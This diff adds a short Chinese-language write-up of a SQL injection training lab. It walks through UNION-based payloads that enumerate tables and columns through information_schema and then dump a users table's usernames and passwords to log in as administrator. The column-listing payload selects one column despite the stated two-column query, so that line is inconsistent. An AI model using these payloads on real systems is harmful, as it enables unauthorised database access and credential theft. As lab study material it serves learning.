@@ -1,0 +1,17 @@
+# 实验7
+本实验category存在SQL注入，要求我们找到存username和password的表，用administrator登录。
+
+依然先确定列数和回显位；
+本题确认了原查询为两列，且两列均可回显；
+那接下来就要获取信息
+
+首先用' union select NULL,table_name from information_schema.tables order by 2--
+  # order by 2让查询结果按字母顺序排序，更方便找目标；
+  # information_schema是non-Oracle特有的视图；
+找到很多表，其中聚焦以user开头的几个表，用以下payload尝试读取这些表中的列：
+' union select column_name from information_schema.columns where table_name='???' order by 2--
+  # 表名一定要用单引号括起来，??? 为占位符；
+  # order by可选；
+当表名用 users_skeawr 时，output 的列有 password_worlqn 和 username_gxkaxc 两列，想必是我们要查找的username和password
+接下来就用简单的联合查询' union select password_worlqn,username_gxkaxc from users_skeawr--
+该payload输出administrator的用户名和口令，用其登录通关。
